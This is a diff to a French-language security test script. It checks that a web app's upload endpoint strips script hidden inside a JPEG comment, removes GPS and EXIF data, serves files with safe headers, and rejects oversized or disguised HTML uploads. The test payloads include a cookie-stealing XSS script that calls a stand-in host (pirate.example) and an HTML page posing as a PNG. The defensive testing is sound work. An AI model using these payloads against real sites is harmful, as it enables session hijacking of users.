@@ -7,6 +7,7 @@
 import { randomBytes } from "node:crypto";
 import bcrypt from "bcryptjs";
 import { PrismaClient } from "@prisma/client";
+import sharp from "sharp";
 
 const BASE = process.env.SECURITE_URL || "http://localhost:3600";
 if (!/^http:\/\/(localhost|127\.0\.0\.1)(:\d+)?$/.test(BASE)) {
@@ -337,6 +338,46 @@ try {
   // ───────────── 5. Fichiers envoyés ─────────────
   const G5 = "Fichiers";
   {
+    // Vraie photo avec position GPS et code caché dans un commentaire : elle doit être acceptée… mais nettoyée.
+    const code = Buffer.from("<script>fetch('https://pirate.example/?c='+document.cookie)</script>");
+    const photo = await sharp({ create: { width: 80, height: 60, channels: 3, background: "#2a7" } })
+      .jpeg()
+      .withExif({ IFD0: { Make: "TelephonePirate" }, IFD3: { GPSLatitudeRef: "N", GPSLatitude: "14/1 41/1 0/1" } })
+      .toBuffer();
+    const piege = Buffer.concat([photo.subarray(0, 2), Buffer.from([0xff, 0xfe, 0, code.length + 2]), code, photo.subarray(2)]);
+    const envoi = await appel("/api/fichiers", {
+      methode: "POST",
+      cookie: agence.cookie,
+      corps: { dataUrl: "data:image/jpeg;base64," + piege.toString("base64") },
+    });
+    verifier(G5, "Vraie photo acceptée", envoi.status === 201, `statut ${envoi.status}`);
+    if (envoi.json?.url) {
+      const servi = await fetch(BASE + envoi.json.url);
+      const octets = Buffer.from(await servi.arrayBuffer());
+      verifier(G5, "Code caché dans une photo : supprimé du fichier enregistré", !octets.includes("<script") && !octets.includes("pirate.example"));
+      verifier(G5, "Position GPS et téléphone retirés de la photo", !octets.includes("TelephonePirate") && (await sharp(octets).metadata()).exif === undefined);
+      verifier(
+        G5,
+        "Photo servie comme une image qu'on ne peut pas exécuter",
+        servi.headers.get("content-type") === "image/jpeg" &&
+          servi.headers.get("x-content-type-options") === "nosniff" &&
+          /sandbox/.test(servi.headers.get("content-security-policy") ?? ""),
+        `type ${servi.headers.get("content-type")}, CSP « ${servi.headers.get("content-security-policy")} »`,
+      );
+    }
+    const lourde = "data:image/jpeg;base64," + Buffer.concat([photo, Buffer.alloc(5_100_000)]).toString("base64");
+    const r0 = await appel("/api/fichiers", { methode: "POST", cookie: agence.cookie, corps: { dataUrl: lourde } });
+    verifier(G5, "Fichier de plus de 5 Mo : refusé", r0.status === 400, `statut ${r0.status}`);
+    // Grande photo légitime (bruit aléatoire, peu compressible) : acceptée sans faire tomber le serveur.
+    const bruit = await sharp(randomBytes(2000 * 1550 * 3), { raw: { width: 2000, height: 1550, channels: 3 } })
+      .jpeg({ quality: 100 })
+      .toBuffer();
+    const r1 = await appel("/api/fichiers", {
+      methode: "POST",
+      cookie: agence.cookie,
+      corps: { dataUrl: "data:image/jpeg;base64," + bruit.toString("base64") },
+    });
+    verifier(G5, "Grande photo (plusieurs Mo) acceptée sans panne", r1.status === 201, `${(bruit.length / 1e6).toFixed(1)} Mo, statut ${r1.status}`);
     const html = "data:image/png;base64," + Buffer.from("<html><script>alert(document.cookie)</script></html>").toString("base64");
     const r = await appel("/api/fichiers", { methode: "POST", cookie: agence.cookie, corps: { dataUrl: html } });
     verifier(G5, "Page piégée déguisée en image : refusée", r.status === 400, `statut ${r.status}`);
@@ -432,6 +473,7 @@ try {
   // ───────────── Ménage ─────────────
   const ids = Object.values(C).map((c) => c.id);
   await db.paiementEnLigne.deleteMany({ where: { utilisateurId: { in: ids } } });
+  await db.fichier.deleteMany({ where: { auteurId: { in: ids } } });
   await db.bien.deleteMany({ where: { auteurId: { in: ids } } });
   await db.utilisateur.deleteMany({ where: { id: { in: ids } } });
   await db.tentative.deleteMany({ where: { OR: [{ cle: { contains: jeton } }, { cle: { contains: "10.77.0." } }, { cle: { contains: "10.9.9." } }] } });
